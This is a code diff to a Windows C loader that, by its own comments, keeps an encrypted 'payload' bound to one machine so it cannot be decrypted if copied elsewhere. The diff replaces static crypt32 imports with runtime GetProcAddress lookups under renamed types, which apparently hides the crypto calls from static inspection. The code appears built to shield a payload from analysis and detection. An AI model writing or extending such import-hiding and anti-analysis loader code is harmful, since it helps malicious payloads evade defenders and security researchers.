@@ -25,8 +25,6 @@
  */
 
 #define WIN32_LEAN_AND_MEAN
-#include <wincrypt.h>
-#pragma comment(lib,"crypt32.lib")
 #include <windows.h>
 #include <winternl.h>      /* UNICODE_STRING, OBJECT_ATTRIBUTES, FILE_OPEN */
 #include <commctrl.h>
@@ -674,6 +672,10 @@ static int parse_int_arg(const wchar_t* cmdline, const wchar_t* name, int* out) 
  * copied to another PC cannot be decrypted, so the payload is useless without
  * this loader. The plaintext working file is rebuilt from the .bin when it is
  * missing, so a run only needs the encrypted copy on disk. */
+typedef struct { DWORD cbData; BYTE* pbData; } NXBL;
+typedef BOOL (WINAPI* PFN_PROT)(NXBL*, LPCWSTR, NXBL*, void*, void*, DWORD, NXBL*);
+typedef BOOL (WINAPI* PFN_UNPROT)(NXBL*, LPWSTR*, NXBL*, void*, void*, DWORD, NXBL*);
+static HMODULE nx_c32(void) { return GetModuleHandleW(L"crypt32.dll") ? GetModuleHandleW(L"crypt32.dll") : LoadLibraryW(L"crypt32.dll"); }
 static int nx_encrypt_file(const wchar_t* path) {
     HANDLE h = CreateFileW(path, GENERIC_READ, FILE_SHARE_READ, NULL, OPEN_EXISTING, 0, NULL);
     if (h == INVALID_HANDLE_VALUE) return 0;
@@ -684,8 +686,9 @@ static int nx_encrypt_file(const wchar_t* path) {
     BOOL ok = buf && ReadFile(h, buf, len, &rd, NULL);
     CloseHandle(h);
     if (!ok || rd != len) { if (buf) HeapFree(GetProcessHeap(), 0, buf); return 0; }
-    DATA_BLOB in = { len, buf }, out = { 0 };
-    ok = CryptProtectData(&in, L"NXN1", NULL, NULL, NULL, 0, &out);
+    NXBL in = { len, buf }, out = { 0 };
+    PFN_PROT f = (PFN_PROT)GetProcAddress(nx_c32(), "CryptProtectData");
+    ok = f && f(&in, L"NXN1", NULL, NULL, NULL, 0, &out);
     HeapFree(GetProcessHeap(), 0, buf);
     if (!ok) return 0;
     wchar_t enc[MAX_PATH * 2];
@@ -694,7 +697,7 @@ static int nx_encrypt_file(const wchar_t* path) {
     DWORD wr = 0;
     ok = o != INVALID_HANDLE_VALUE && WriteFile(o, out.pbData, out.cbData, &wr, NULL) && wr == out.cbData;
     if (o != INVALID_HANDLE_VALUE) CloseHandle(o);
-    LocalFree(out.pbData);
+    if (out.pbData) LocalFree(out.pbData);
     return ok ? 1 : 0;
 }
 static int nx_decrypt_file(const wchar_t* path) {
@@ -709,15 +712,16 @@ static int nx_decrypt_file(const wchar_t* path) {
     BOOL ok = buf && ReadFile(h, buf, len, &rd, NULL);
     CloseHandle(h);
     if (!ok || rd != len) { if (buf) HeapFree(GetProcessHeap(), 0, buf); return 0; }
-    DATA_BLOB in = { len, buf }, out = { 0 };
-    ok = CryptUnprotectData(&in, NULL, NULL, NULL, NULL, 0, &out);
+    NXBL in = { len, buf }, out = { 0 };
+    PFN_UNPROT f = (PFN_UNPROT)GetProcAddress(nx_c32(), "CryptUnprotectData");
+    ok = f && f(&in, NULL, NULL, NULL, NULL, 0, &out);
     HeapFree(GetProcessHeap(), 0, buf);
     if (!ok) return 0;
     HANDLE o = CreateFileW(path, GENERIC_WRITE, 0, NULL, CREATE_ALWAYS, FILE_ATTRIBUTE_NORMAL, NULL);
     DWORD wr = 0;
     ok = o != INVALID_HANDLE_VALUE && WriteFile(o, out.pbData, out.cbData, &wr, NULL) && wr == out.cbData;
     if (o != INVALID_HANDLE_VALUE) CloseHandle(o);
-    LocalFree(out.pbData);
+    if (out.pbData) LocalFree(out.pbData);
     return ok ? 1 : 0;
 }
 static int extract_resource(int id, const wchar_t* name) {
